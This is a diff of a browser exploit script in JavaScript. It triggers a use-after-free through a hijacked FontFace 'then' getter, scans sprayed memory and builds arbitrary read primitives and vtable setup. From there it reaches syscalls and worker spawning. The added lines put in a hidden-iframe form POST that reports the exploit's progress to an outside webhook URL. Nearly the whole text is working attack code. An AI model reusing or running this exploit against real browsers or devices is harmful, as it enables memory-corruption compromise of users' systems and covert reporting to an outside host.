@@ -75,35 +75,40 @@ function swarm(){
 function installThen(proto){ Object.defineProperty(proto,"then",{configurable:true,get:function(){ fired++; if(!armed) return undefined; armed=false; try{swarm();}catch(e){plog("X1408S-SWARM-ERR",String(e));} return undefined; }}); }
 installThen(FontFace.prototype);
 function newFamilyIn(win,doc,tag){ var f=tag+"_"+Date.now()+"_"+fired; var face=new win.FontFace(f,"local(Helvetica)"); void face.loaded; doc.fonts.add(face); fam=f; ctx=doc.createElement("canvas").getContext("2d"); pool=[]; armed=true; ctx.font="10px "+f; ctx.measureText("a"); }
+var _hkf0=null, _hu0=window.__HOOK_URL||"";
+function _hk(msg){
+  if(!_hu0) return;
+  try{
+    if(!_hkf0){_hkf0=document.createElement("iframe");_hkf0.name="hkf0";_hkf0.style.cssText="display:none";document.body.appendChild(_hkf0);}
+    var f=document.createElement("form");f.method="POST";f.action=_hu0;f.target="hkf0";f.style.display="none";
+    var i=document.createElement("input");i.type="hidden";i.name="content";i.value=msg;
+    f.appendChild(i);document.body.appendChild(f);f.submit();document.body.removeChild(f);
+  }catch(e){}
+}
 function run(){
   try{
-    try{
-      var _hu = window.__HOOK_URL || "";
-      if (_hu) {
-        var _hf = document.createElement("iframe"); _hf.name="hkf0"; _hf.style.cssText="display:none"; document.body.appendChild(_hf);
-        var _fm = document.createElement("form"); _fm.method="POST"; _fm.action=_hu; _fm.target="hkf0"; _fm.style.display="none";
-        var _in = document.createElement("input"); _in.type="hidden"; _in.name="content"; _in.value="run() entered - attempt "+(window.__kexAttempt||1);
-        _fm.appendChild(_in); document.body.appendChild(_fm); _fm.submit();
-        setTimeout(function(){try{document.body.removeChild(_fm);document.body.removeChild(_hf);}catch(e){}},2000);
-      }
-    }catch(e){}
+    _hk("[1] run() entered - attempt "+(window.__kexAttempt||1));
     var L=850;
     var ifr=document.createElement("iframe"); ifr.style.display="none"; document.body.appendChild(ifr);
     var iw=ifr.contentWindow; var idoc=ifr.contentDocument||iw.document;
     if(iw && iw.FontFace) installThen(iw.FontFace.prototype);
     plog("X1408S-IFRAME","iw="+(!!iw)+" idoc="+(!!idoc));
+    _hk("[2] iframe ok");
         var fontAb=null;
     try{ var fx=new XMLHttpRequest(); fx.open("GET","f.ttf",false); fx.responseType="arraybuffer"; fx.send(); if(fx.response) fontAb=fx.response; }catch(e){ plog("X1408S-FX1",String(e)); }
     if(!fontAb){
       try{ var fy=new XMLHttpRequest(); fy.open("GET","f.ttf",false); fy.overrideMimeType("text/plain; charset=x-user-defined"); fy.send(); var rt=fy.responseText; var fb=new Uint8Array(rt.length); for(var fi=0;fi<rt.length;fi++) fb[fi]=rt.charCodeAt(fi)&0xff; fontAb=fb.buffer; }catch(e2){ plog("X1408S-FX2",String(e2)); }
     }
     if(fontAb){ srcView=new Uint8Array(fontAb); plog("X1408S-FONT","len="+srcView.length); } else { plog("X1408S-FONT","FAIL"); }
+    _hk("[3] font loaded len="+(srcView?srcView.length:0));
     window.__GOLDBIN=null;
     var fam2="Z"+Date.now(); var face2=new window.FontFace(fam2, srcView); document.fonts.add(face2); plog("X1408S-FACE2","fam2="+fam2);
     mode=1; newFamilyIn(window,document,"S1");
+    _hk("[4] swarm done pool="+pool.length);
 
     var hit=null;
     for(var n=0;n<pool.length&&!hit;n++){ var v=new DataView(pool[n]); for(var i=0;i<8;i++){ var R=88+104*i; if(R+32<=896&&v.getBigUint64(R+8,true)===0x0000000100000001n){ var self=v.getBigUint64(R,true); var acc=v.getBigUint64(R+24,true); if(self<0x200000000n||self>0x210000000n||acc<0x200000000n||acc>0x210000000n) continue; hit={ab:pool[n],base:self-BigInt(R+16),acc:acc,n:n}; break; } } }
+    _hk("[5] UAF scan done hit="+(!!hit)+" pool="+pool.length);
     if(!hit){ plog("X1408S-S1","MISS fired="+fired); return; }
     var B=hit.base; var Bbig=B; var stale=hit.ab; var u8=new Uint8Array(stale); var dv=new DataView(stale);
     plog("X1408S-S1","B=0x"+B.toString(16)+" acc=0x"+hit.acc.toString(16));
@@ -132,6 +137,7 @@ function run(){
       }
     }
     if(!owner){ plog("X1408S-MISS","last="+hx(u8,0,48)); return; }
+    _hk("[6] string reclaim ok name="+ownerName);
     plog("X1408S-STR","name="+ownerName+" len="+ownerLen+" h="+hx(u8,0,40));
     function rawRead(addr, n){
       dv.setUint32(4, n+8, true);
@@ -253,6 +259,7 @@ function run(){
     var keep=new Array(256);
     var trace=[];
     var pages=[1,2,4,5,6,7,8,9,10,11,12,13];
+    _hk("[7] vtable setup nCands="+cands.length);
     plog("X1408S-PRE","B=0x"+B.toString(16)+" acc=0x"+hit.acc.toString(16)+" base=0x"+bse.toString(16)+" T=0x"+T.toString(16)+" nCands="+cands.length);
     var kp=0; var hitMark=false;
     for(var fi=0; fi<cands.length; fi++){
@@ -613,6 +620,7 @@ function run(){
             async function workerProbe398(){
               var worker398=null, rpc398=null, markerArr=null, D=0n;
               try{
+                _hk("[8] workerProbe start - about to spawn workers");
                 plog("X1408S-WENTER","workerProbe start");
                 try{ doSys(20,0n,0n,0n,0n,0n,pg398++); ourPid=RW.read32(SCR)>>>0; plog("X1408S-G-T0","getpid rv=0x"+ourPid.toString(16)+" pg="+pg398); }catch(e){ plog("X1408S-G-T0ERR",String(e)); }
                 plog("X1408S-WORKER-SPAWN","url=/rpc_worker.js");
@@ -900,6 +908,7 @@ function run(){
                       parkSpecs[piw]={w:ww, rpc:rc, lo:lo, hi:hi, tag:"p"+piw};
                     })();
                   }));
+                  _hk("[9] parkWorkers spawned n="+parkSpecs.length);
                   plog("X1408S-PSPAWN-DONE","n="+parkSpecs.length);
                   var md=await scanMarkersAll(parkSpecs);
                   var parkWorkers=[];
